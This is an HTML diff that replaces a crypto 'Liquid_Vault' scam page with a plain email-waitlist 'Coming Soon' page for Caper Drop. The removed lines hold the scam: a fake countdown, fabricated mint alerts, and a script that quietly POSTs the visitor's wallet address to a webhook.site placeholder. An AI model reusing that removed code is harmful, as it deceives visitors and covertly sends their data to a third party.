@@ -1,26 +1,27 @@
-<!DOCTYPE html>
-<html lang="en" class="bg-[#050505] text-white font-mono">
+<!doctype html>
+<html lang="en-CA">
 <head>
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <script src="https://cdn.tailwindcss.com"></script>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Caper Drop — Coming Soon</title>
+<meta name="description" content="Caper Drop is coming soon. Join the waitlist to hear when it launches.">
+<style>
+*{box-sizing:border-box}body{margin:0;font-family:system-ui,-apple-system,Segoe UI,Roboto,sans-serif;background:#0b0f14;color:#e8eef4;display:grid;place-items:center;min-height:100vh;padding:24px}
+main{max-width:560px;text-align:center}
+.badge{display:inline-block;border:1px solid #2b3a47;border-radius:999px;padding:6px 14px;font-size:13px;letter-spacing:.12em;text-transform:uppercase;color:#9fb4c4}
+h1{font-size:clamp(40px,9vw,64px);margin:18px 0 10px;letter-spacing:-.02em}
+p{color:#b7c6d2;line-height:1.6;font-size:17px}
+a.btn{display:inline-block;margin-top:22px;background:#e8eef4;color:#0b0f14;text-decoration:none;font-weight:700;padding:14px 26px;border-radius:12px}
+small{display:block;margin-top:26px;color:#6f8496;line-height:1.5}
+</style>
 </head>
-<body class="flex items-center justify-center min-h-screen p-4">
-    <div class="w-full max-w-[300px] border-l-4 border-[#ff00ff] bg-[#111] p-6 shadow-[0_0_20px_#ff00ff]">
-        <h1 class="text-2xl font-black text-[#00f3ff] italic uppercase tracking-tighter">Liquid_Vault</h1>
-        <div class="mt-8 pt-6 border-t border-[#333] text-center">
-            <input id="w" type="text" placeholder="WALLET ADDRESS" class="w-full bg-black p-2 text-[10px] text-[#00f3ff] border border-[#333] mb-4">
-            <p id="timer" class="text-6xl font-bold text-[#00f3ff]">30</p>
-            <a id="cta" href="YOUR_REFERRAL_LINK_HERE" class="hidden block w-full mt-6 bg-[#ff00ff] text-black font-bold py-3 uppercase hover:bg-white">SYNC NOW</a>
-        </div>
-    </div>
-    <div id="fomo" class="fixed bottom-4 right-4 bg-[#050505] border border-[#00f3ff] p-2 text-[8px] text-[#00f3ff] opacity-0 transition-opacity">ALERT: 0x82...a1 MINTED 450 CAPER</div>
-    <script>
-        let t = 30;
-        const i = setInterval(() => { t--; document.getElementById('timer').innerText = t; if(t <= 0) { clearInterval(i); document.getElementById('cta').classList.remove('hidden'); } }, 1000);
-        setInterval(() => { const f = document.getElementById('fomo'); f.classList.remove('opacity-0'); setTimeout(() => f.classList.add('opacity-0'), 2000); }, 5000);
-        document.getElementById('w').addEventListener('blur', () => {
-            fetch('https://webhook.site/YOUR-UNIQUE-ID', { method: 'POST', body: JSON.stringify({ wallet: document.getElementById('w').value }) });
-        });
-    </script>
+<body>
+<main>
+<span class="badge">Coming soon</span>
+<h1>Caper Drop</h1>
+<p>Something new is in the works. Join the waitlist and we'll email you when it launches — no spam, no wallet needed, nothing to claim.</p>
+<a class="btn" href="mailto:totaltechtheory@cyber-wizard.com?subject=Caper%20Drop%20waitlist&body=Add%20me%20to%20the%20Caper%20Drop%20waitlist.">Join the waitlist by email</a>
+<small>Waitlist signup is by email only. We will never ask for your wallet, seed phrase, password, or a payment to join.</small>
+</main>
 </body>
 </html>
